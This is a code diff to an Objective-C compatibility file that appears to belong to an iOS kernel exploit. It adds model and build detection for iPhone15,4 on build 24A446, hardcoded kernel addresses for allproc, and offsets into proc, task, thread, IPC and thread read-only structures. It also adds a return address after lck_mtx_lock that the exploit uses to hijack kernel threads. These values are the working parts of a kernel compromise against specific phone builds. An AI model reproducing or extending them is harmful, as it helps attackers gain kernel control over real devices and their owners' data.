@@ -1,9 +1,15 @@
 #import "rc_compat.h"
 
+#import <sys/sysctl.h>
+
 // 24B156 static address of allproc (kernel __DATA).  Runtime address is
 // static + slide.  Obtained from the XPF-resolved symbol table on device:
 // runtime 0xfffffff050758200 - slide 0x45a98000 = 0xfffffff00acc0200.
-#define RC_ALLPROC_STATIC 0xfffffff00acc0200ULL
+#define RC_ALLPROC_STATIC_24B156 0xfffffff00acc0200ULL
+
+// iPhone15,4 / 24A446 static address of allproc (kernel __DATA), from the
+// exact 24A446 kernelcache (ios-offsets-db probe). Runtime = static + slide.
+#define RC_ALLPROC_STATIC_IPHONE15_24A446 0xfffffff00af58180ULL
 
 // 39-bit kernel VA canonicalization used across the exploit (data-PAC bits
 // live above bit 38).
@@ -19,14 +25,89 @@ static BOOL RCKernelPtr(uint64_t v)
     return top >= 0xffffffc0 && top <= 0xfffffff0;
 }
 
+static BOOL RCSysctlEquals(const char *name, const char *want)
+{
+    char value[64] = {0};
+    size_t size = sizeof(value);
+    if (sysctlbyname(name, value, &size, NULL, 0) != 0 || size == 0) {
+        return NO;
+    }
+    value[sizeof(value) - 1] = '\0';
+    return strcmp(value, want) == 0;
+}
+
+static BOOL RCLegacyTargetIsIPhone15_24A446(void)
+{
+    return RCSysctlEquals("hw.machine", "iPhone15,4") &&
+        RCSysctlEquals("kern.osversion", "24A446");
+}
+
 void rc_compat_init(uint64_t slide)
 {
     memset(&gSystemInfo, 0, sizeof(gSystemInfo));
     gSystemInfo.kernelConstant.slide = slide;
-    gSystemInfo.kernelSymbol.allproc = RC_ALLPROC_STATIC;
+
+    if (RCLegacyTargetIsIPhone15_24A446()) {
+        // Candidate static layout for iPhone15,4 / 27.0.1 (24A446), derived
+        // from the exact kernelcache (XNU 13432.2.10~2) and the lara
+        // iphone15,4-24a446 profile. Compared with the 24B156 A13 layout the
+        // thread/machine fields below are +8, ctid is +16, and the task tail
+        // fields are +40 (task size 0x6a0, proc size 0x780).
+        gSystemInfo.kernelSymbol.allproc =
+            RC_ALLPROC_STATIC_IPHONE15_24A446;
+        gSystemInfo.kernelStruct.proc.pid = 0x60;
+        gSystemInfo.kernelStruct.proc.name = 0x56d;
+        gSystemInfo.kernelStruct.proc.struct_size = 0x780; // 0xe20 - 0x6a0
+
+        gSystemInfo.kernelStruct.task.itk_space = 0x310;
+        gSystemInfo.kernelStruct.task.map = 0x28;
+        gSystemInfo.kernelStruct.task.threads = 0x50;
+        gSystemInfo.kernelStruct.task.exc_guard = 0x614;
+
+        gSystemInfo.kernelStruct.vm_map.pmap = 0x58;
+        gSystemInfo.kernelStruct.pmap.ttep = 0x08;
+
+        gSystemInfo.kernelStruct.ipc_space.table = 0x48;
+        gSystemInfo.kernelStruct.ipc_entry.object = 0x00;
+        gSystemInfo.kernelStruct.ipc_entry.struct_size = 0x18;
+        gSystemInfo.kernelStruct.ipc_port.kobject = 0x50;
+
+        gSystemInfo.kernelStruct.thread.chain = 0x400;
+        gSystemInfo.kernelStruct.thread.t_tro = 0x410;
+        gSystemInfo.kernelStruct.thread.mutex_data = 0x438;
+        gSystemInfo.kernelStruct.thread.ctid = 0x4e8;
+        gSystemInfo.kernelStruct.thread.ast = 0x42c;
+        gSystemInfo.kernelStruct.thread.saved_state = 0x108;
+        gSystemInfo.kernelStruct.thread.machine_flags = 0x100;
+        gSystemInfo.kernelStruct.thread.options = 0xc8;
+        gSystemInfo.kernelStruct.thread.cpu_data_p = 0x1b8;
+        gSystemInfo.kernelStruct.thread.kstackptr = 0x150;
+        gSystemInfo.kernelStruct.thread.exc_osreason = 0x3b0;
+        gSystemInfo.kernelStruct.thread.exc_type = 0x3b4;
+        gSystemInfo.kernelStruct.thread.exc_code = 0x3b8;
+        gSystemInfo.kernelStruct.thread.exc_subcode = 0x3c0;
+
+        gSystemInfo.kernelStruct.cpu.active_thread = 0x30;
+        gSystemInfo.kernelStruct.cpu.pending_ast = 0x4c;
+
+        gSystemInfo.kernelStruct.tro.proc = 0x18;
+        gSystemInfo.kernelStruct.tro.task = 0x28;
+        gSystemInfo.kernelStruct.tro.exc_actions = 0x30;
+
+        // thread_set_exception_ports_internal keeps tro in x27 across the
+        // slow-path lck_mtx_lock call at 0xfffffff00a3da590 and continues at
+        // 0xfffffff00a3da594; lck_mtx_lock (0xfffffff00a3e200c) spills x27
+        // at fp-0x48 (stp x28,x27,[sp,#0x10]; fp = sp+0x60).
+        gSystemInfo.kernelStruct.lr_after_mtx_lock =
+            0xfffffff00a3da594ULL;
+        return;
+    }
+
+    gSystemInfo.kernelSymbol.allproc = RC_ALLPROC_STATIC_24B156;
 
     // struct proc (24B156; task = proc + sizeof(proc) since iOS 16)
     gSystemInfo.kernelStruct.proc.pid = 0x60;
+    gSystemInfo.kernelStruct.proc.name = 0x55c;
     gSystemInfo.kernelStruct.proc.struct_size = 0x768;
 
     // struct task
@@ -45,6 +126,33 @@ void rc_compat_init(uint64_t slide)
     gSystemInfo.kernelStruct.ipc_entry.object = 0x00;
     gSystemInfo.kernelStruct.ipc_entry.struct_size = 0x18;
     gSystemInfo.kernelStruct.ipc_port.kobject = 0x50;
+
+    // Live-verified legacy RemoteCall thread layout (24B156, A13).
+    gSystemInfo.kernelStruct.thread.chain = 0x3f8;
+    gSystemInfo.kernelStruct.thread.t_tro = 0x408;
+    gSystemInfo.kernelStruct.thread.mutex_data = 0x430;
+    gSystemInfo.kernelStruct.thread.ctid = 0x4d8;
+    gSystemInfo.kernelStruct.thread.ast = 0x424;
+    gSystemInfo.kernelStruct.thread.saved_state = 0x108;
+    gSystemInfo.kernelStruct.thread.machine_flags = 0x100;
+    gSystemInfo.kernelStruct.thread.options = 0xc8;
+    gSystemInfo.kernelStruct.thread.cpu_data_p = 0x1b0;
+    gSystemInfo.kernelStruct.thread.kstackptr = 0x150;
+    gSystemInfo.kernelStruct.thread.exc_osreason = 0x3a8;
+    gSystemInfo.kernelStruct.thread.exc_type = 0x3ac;
+    gSystemInfo.kernelStruct.thread.exc_code = 0x3b0;
+    gSystemInfo.kernelStruct.thread.exc_subcode = 0x3b8;
+
+    gSystemInfo.kernelStruct.cpu.active_thread = 0x30;
+    gSystemInfo.kernelStruct.cpu.pending_ast = 0x4c;
+
+    gSystemInfo.kernelStruct.tro.proc = 0x18;
+    gSystemInfo.kernelStruct.tro.task = 0x28;
+    gSystemInfo.kernelStruct.tro.exc_actions = 0x30;
+
+    // lck_mtx_lock called at 0xfffffff00a165388; continues at 0xfffffff00a16538c.
+    gSystemInfo.kernelStruct.lr_after_mtx_lock =
+        0xfffffff00a16538cULL;
 }
 
 int kreadbuf(uint64_t va, void *out, size_t len)
